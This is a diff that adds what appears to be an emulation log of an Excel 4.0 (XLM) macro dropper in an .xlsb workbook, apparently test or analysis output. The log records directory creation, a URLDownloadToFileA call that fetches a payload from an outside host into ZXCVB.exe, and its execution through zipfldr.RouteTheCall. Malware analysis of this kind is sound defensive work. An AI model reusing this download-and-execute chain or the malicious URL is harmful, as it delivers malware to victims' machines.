@@ -1,0 +1,15 @@
+DOC:document                                     , Load              , opened Excel binary workbook (.xlsb); container: OPC/OOXML ZIP package
+DOC:document                                     , Load              , XLM workbook loaded; entry point: ListSign!A1
+DOC:document                                     , EmulationFlow     , XLM flow: exact; entrypoint: ListSign!A1
+XLM:A1151                                        , HostAction        , REGISTER(B1150,B1151,B1152,B1153,,1,9)
+XLM:A1152                                        , HostAction        , CALL("Kernel32","CreateDirectoryA","JCJ","C:\SRTYX\",0)
+WINRT                                            , CallDLL           , kernel32.CreateDirectoryA(lpPathName="C:\SRTYX\",lpSecurityAttributes=0x0) -> TRUE [FullEvaluation]
+XLM:A1153                                        , HostAction        , CALL("Kernel32","CreateDirectoryA","JCJ","C:\SRTYX\XAneDFEX\",0)
+WINRT                                            , CallDLL           , kernel32.CreateDirectoryA(lpPathName="C:\SRTYX\XAneDFEX\",lpSecurityAttributes=0x0) -> TRUE [FullEvaluation]
+XLM:A1154                                        , HostAction        , REGISTER(B1166&B1167&B1168&B1160,B1166&B1167&B1168&B1163&B1164&B1165,B1154,B1155,,1,9)
+XLM:A1155                                        , HostAction        , CALL("URLMon","URLDownloadToFileA","JJCCJJ",0,"http://taylorgolob.com/606914.сnd","C:\SRTYX\XAneDFEX\ZXCVB.exe",1,0)
+WINRT                                            , CallDLL           , urlmon.URLDownloadToFileA(0,"http://taylorgolob.com/606914.сnd","C:\SRTYX\XAneDFEX\ZXCVB.exe",1,0) -> 0 [PartialEvaluation]
+XLM:A1156                                        , HostAction        , REGISTER(B1159,B1169&B1170&B1171&B1172,B1161,B1162,,1,9)
+XLM:A1157                                        , HostAction        , CALL("zipfldr","RouteTheCall","JJCCCJ",0,"XTYUDVEM","C:\SRTYX\XAneDFEX\ZXCVB.exe","",0)
+WINRT                                            , CallDLL           , zipfldr.RouteTheCall(0,"XTYUDVEM","C:\SRTYX\XAneDFEX\ZXCVB.exe","",0) -> 0 [PartialEvaluation]
+XLM:A1163                                        , End               , HALT()
